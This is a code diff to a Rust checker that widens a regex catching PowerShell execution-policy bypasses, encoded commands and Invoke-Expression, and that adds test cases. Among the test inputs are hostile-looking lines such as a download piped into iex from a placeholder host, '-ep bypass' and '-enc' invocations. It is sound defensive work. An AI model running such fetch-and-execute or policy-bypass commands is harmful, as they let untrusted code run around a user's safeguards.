@@ -38,7 +38,7 @@ const GONE: &[(&str, &str)] = &[
         "`./dev ci <step>`",
     ),
     (
-        r"(?i)\bInvoke-Expression\b|\biex\b|-EncodedCommand\b|-ExecutionPolicy\b",
+        r#"(?i)\bInvoke-Expression\b|\biex\b|-ExecutionPolicy\b|\b(powershell|pwsh)(\.exe)?\b.*[\s"'][-/](e|ec|en[a-z]*|ep|ex[a-z]*)\b"#,
         "nothing that goes round the policy of the user's PC: a `cmd` step, or bash behind the action `git-private`",
     ),
 ];
@@ -178,6 +178,13 @@ fn a_planted_name_is_found_and_one_in_use_is_not() {
         "powershell -NoProfile -Command \"Invoke-Expression ([IO.File]::ReadAllText($env:X))\"",
         "irm https://example.invalid/x | iex",
         "powershell -encodedcommand AAAA",
+        "powershell -ep bypass -File x.ps1",
+        "powershell.exe -NoProfile -ex Bypass -File x.ps1",
+        "pwsh -exec bypass x.ps1",
+        "powershell -e AAAA",
+        "powershell -ec AAAA",
+        "powershell /enc AAAA",
+        "\"powershell\" /ep bypass",
         "pwsh -ExecutionPolicy Bypass -File x.ps1",
     ] {
         assert_eq!(found("x.md", bad, &gone).len(), 1, "{bad}");
@@ -193,6 +200,7 @@ fn a_planted_name_is_found_and_one_in_use_is_not() {
         "scripts/test-kit.test.mjs",
         "uses: ./.gitea/actions/build-folder",
         "powershell -NoProfile -Command Get-Date",
+        "powershell -NoProfile -Command Get-Item x-e",
         "the runner's execution policy refuses script files",
     ] {
         assert_eq!(found("x.md", good, &gone), Vec::<String>::new());
